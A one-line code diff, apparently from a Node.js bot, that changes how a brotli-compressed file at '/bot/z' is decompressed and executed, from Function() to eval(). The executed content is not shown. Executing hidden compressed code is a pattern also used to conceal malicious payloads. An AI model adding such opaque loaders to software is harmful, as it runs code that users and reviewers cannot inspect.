@@ -1,1 +1,1 @@
-Function(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/z')))()
+eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/z')))
